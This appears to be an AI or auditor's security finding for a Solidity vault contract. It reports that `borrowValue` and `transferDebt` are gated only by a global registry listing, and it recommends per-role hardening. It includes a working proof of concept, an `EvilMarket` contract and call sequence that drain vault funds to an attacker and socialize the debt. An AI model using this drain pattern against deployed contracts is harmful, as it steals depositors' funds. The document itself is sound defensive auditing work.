@@ -1,0 +1,71 @@
+I found **access-control design weaknesses** centered on the `Vault` privilege boundary.
+
+---
+
+### 1) `Vault.borrowValue` (Vault.sol, around function `borrowValue(...)`)
+**Issue:** Privileged action guarded only by `onlyMarket` where `onlyMarket` is:
+
+```solidity
+require(IRegistry(registry).isListed(msg.sender), "ERROR_ONLY_MARKET");
+```
+
+This is a **global registry check**, not a vault-scoped role.  
+So **any listed market** can borrow this vault’s underlying to arbitrary `_to`.
+
+#### Why this is an access-control issue
+`borrowValue` is effectively a mint-like debt issuance primitive (moves real vault funds).  
+Access is too broad for such a sensitive operation.
+
+---
+
+### 2) `Vault.transferDebt` (Vault.sol, around function `transferDebt(uint256 _amount)`)
+**Issue:** Also only protected by the same broad `onlyMarket`.
+
+A listed market can move its own debt to `debts[address(0)]` (system debt) without tighter policy/state checks in `Vault`.
+
+#### Why this is an access-control issue
+This enables debt socialization from any listed market, instead of limiting to specific market types / flows (e.g., only during validated payout/resolution paths).
+
+---
+
+## Proof of Concept (combined exploit path)
+
+### Setup
+1. Deploy `Ownership`, `Registry`, token, and `Vault`.
+2. Deploy malicious market contract:
+
+```solidity
+contract EvilMarket {
+    IVault public vault;
+    address public attacker;
+
+    constructor(address _vault, address _attacker) {
+        vault = IVault(_vault);
+        attacker = _attacker;
+    }
+
+    function drain(uint256 amt) external {
+        vault.borrowValue(amt, attacker);               // take vault funds
+        vault.transferDebt(vault.debts(address(this))); // push debt to system debt
+    }
+}
+```
+
+3. Register `EvilMarket` in `Registry` via `supportMarket` (authorized caller: factory or owner).
+
+### Attack
+4. Call `EvilMarket.drain(vault.available())`.
+
+### Result
+- Attacker receives vault tokens.
+- `EvilMarket` debt can be shifted to `debts[address(0)]`.
+- Vault is drained while debt is socialized.
+
+---
+
+## Notes
+This is a **role-model weakness**: `isListed` is too coarse for highly privileged Vault methods.  
+Recommended hardening:
+- Separate roles per operation (e.g., `canBorrow`, `canTransferDebt`).
+- Scope authorization per vault/token and market type.
+- Optionally enforce state proofs/callers for debt-transfer paths.
